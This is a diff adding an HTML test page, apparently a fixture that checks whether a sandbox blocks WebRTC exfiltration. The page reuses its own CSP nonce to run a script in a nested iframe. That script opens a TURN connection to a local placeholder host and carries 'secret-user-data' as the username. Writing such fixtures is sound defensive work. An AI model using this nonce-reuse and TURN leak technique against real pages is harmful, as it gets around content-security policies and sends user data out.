@@ -1,0 +1,8 @@
+<div>one</div><div>two</div><div>three</div>
+<script>
+// the page copies its own nonce (document.currentScript.nonce is readable by its script), so the policy lets the nested frame's script run:
+// only the preload (removal of the WebRTC classes in every frame) stands between it and the TURN server
+var n = document.currentScript.nonce;
+var inner = "var t=function(u){return{urls:u,username:'secret-user-data',credential:'x'}};var pc=new RTCPeerConnection({iceServers:[t('turn:127.0.0.1:__TCP__?transport=tcp'),t('turns:127.0.0.1:__TCP__')]});pc.createDataChannel('x');pc.createOffer().then(function(o){return pc.setLocalDescription(o)});";
+try { var f = document.createElement("iframe"); f.srcdoc = "<script nonce='" + n + "'>" + inner + "<\/script>"; document.body.appendChild(f); } catch (e) {}
+</script>
